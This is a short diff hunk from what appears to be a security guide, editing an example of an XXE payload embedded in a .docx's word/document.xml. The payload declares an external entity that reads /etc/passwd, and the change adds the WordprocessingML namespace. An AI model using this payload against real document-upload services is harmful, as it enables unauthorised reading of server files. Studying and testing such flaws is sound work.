@@ -411,7 +411,7 @@ Example: editing `word/document.xml` inside a `.docx`:
 ```xml
 <?xml version="1.0" encoding="UTF-8" standalone="yes"?>
 <!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>
-<w:document>
+<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main">
   <w:body>
     <w:p><w:r><w:t>&xxe;</w:t></w:r></w:p>
   </w:body>
